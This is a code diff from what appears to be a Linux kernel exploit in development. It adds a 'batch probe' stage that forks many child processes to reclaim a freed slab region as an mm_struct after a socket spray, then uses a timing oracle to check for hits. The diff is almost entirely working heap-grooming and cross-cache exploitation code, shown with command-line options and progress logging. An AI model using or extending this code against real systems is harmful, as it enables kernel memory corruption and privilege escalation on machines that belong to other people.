@@ -296,6 +296,37 @@ static int helper_oracle(uint64_t S, int *hit_j, uint64_t *fast,
     return g_h->hit;
 }
 
+/* ---- batch probe: grab S as an mm slab within ~1s of wave2 -----------
+ * Fork N probe children right after wave2/spray; they consume N mm_structs
+ * in fork order, so S (36 consecutive objects) is grabbed by one of them
+ * before system order-3 churn can steal it from buddy.  Each probed child
+ * builds its pile on demand, then H checks whether its mm lies in S.
+ * --------------------------------------------------------------------- */
+struct pshm { volatile int cmd, ready, done, made; };
+static int g_batch = 0, g_batch_step = 12;
+static int g_probe_idx;
+
+static void probe_child(struct pshm *sh) {
+    prctl(PR_SET_PDEATHSIG, SIGKILL, 0, 0, 0);
+    if (getppid() == 1) _exit(0);
+    pin_cpu(g_parent_cpu);
+    while (__atomic_load_n(&sh->cmd, __ATOMIC_ACQUIRE) == 0) usleep(1000);
+    uint32_t *a1 = mmap((void *)O_PILE_VA1, 4096, PROT_READ | PROT_WRITE,
+                        MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+    uint32_t *a2 = mmap((void *)O_PILE_VA2, 4096, PROT_READ | PROT_WRITE,
+                        MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+    if (a1 == MAP_FAILED || a2 == MAP_FAILED) _exit(1);
+    *a1 = 0; *a2 = 0;
+    pthread_t *tids = calloc((size_t)g_oracle_threads, sizeof(*tids));
+    int made = pile_build(a1, a2, g_oracle_threads, tids);
+    usleep(60000);
+    sh->made = made;
+    __atomic_store_n(&sh->ready, 1, __ATOMIC_RELEASE);
+    while (!__atomic_load_n(&sh->done, __ATOMIC_ACQUIRE)) usleep(1000);
+    pile_teardown(a1, a2, tids, made);
+    _exit(0);
+}
+
 static int g_bv[RC_MAX_SOCKS][2]; /* burst: exactly 1 dgram each */
 static int g_sv[RC_MAX_SOCKS][2]; /* spray: many dgrams each */
 static int g_burst_sent, g_spray_sent;
@@ -366,6 +397,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--oracle-threads") && i + 1 < argc) g_oracle_threads = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--oracle-selftest")) g_oracle_selftest = 1;
         else if (!strcmp(argv[i], "--helper-only")) g_helper_only = 1;
+        else if (!strcmp(argv[i], "--batch") && i + 1 < argc) g_batch = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--batch-step") && i + 1 < argc) g_batch_step = atoi(argv[++i]);
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -619,6 +652,55 @@ int main(int argc, char **argv) {
         }
         printf("[rc] sweep done hits=%d\n", hits);
         fflush(stdout);
+    }
+
+    /* ---- 7c. batch probe: grab S as mm slab and test every step ------ */
+    if (g_batch > 0) {
+        if (g_batch_step < 1) g_batch_step = 1;
+        struct pshm *ps = mmap(NULL, (size_t)g_batch * sizeof(struct pshm),
+                               PROT_READ | PROT_WRITE,
+                               MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+        if (ps == MAP_FAILED) { printf("[rc] batch mmap failed\n"); }
+        else {
+            memset(ps, 0, (size_t)g_batch * sizeof(struct pshm));
+            int nf = 0;
+            for (int i = 0; i < g_batch; i++) {
+                pid_t p = fork();
+                if (p == 0) { probe_child(&ps[i]); _exit(0); }
+                if (p < 0) { printf("[rc] batch fork failed at %d errno=%d\n", i, errno); break; }
+                nf++;
+            }
+            printf("[rc] batch forked=%d t=%llums\n", nf,
+                   (unsigned long long)(now_ms() - t0));
+            fflush(stdout);
+            int hits = 0, tested = 0;
+            for (int i = 0; i < nf; i += g_batch_step) {
+                __atomic_store_n(&ps[i].cmd, 1, __ATOMIC_RELEASE);
+                int w = 0;
+                while (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE) && w++ < 3000)
+                    usleep(1000);
+                if (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE)) {
+                    printf("[rc] batch idx=%d not ready\n", i);
+                    continue;
+                }
+                int hitj = -1;
+                uint64_t fast = 0, m1 = 0, m2 = 0;
+                int hit = helper_oracle(S, &hitj, &fast, &m1, &m2);
+                tested++;
+                if (hit) {
+                    hits++;
+                    printf("[rc] batch HIT idx=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
+                           i, hitj, (unsigned long long)fast,
+                           (unsigned long long)m1, (unsigned long long)m2,
+                           (unsigned long long)(now_ms() - t0));
+                    fflush(stdout);
+                }
+                __atomic_store_n(&ps[i].done, 1, __ATOMIC_RELEASE);
+            }
+            printf("[rc] batch done tested=%d hits=%d t=%llums\n", tested, hits,
+                   (unsigned long long)(now_ms() - t0));
+            fflush(stdout);
+        }
     }
 
     /* ---- 8. optional probe: new mm slab must NOT be S anymore --------- */
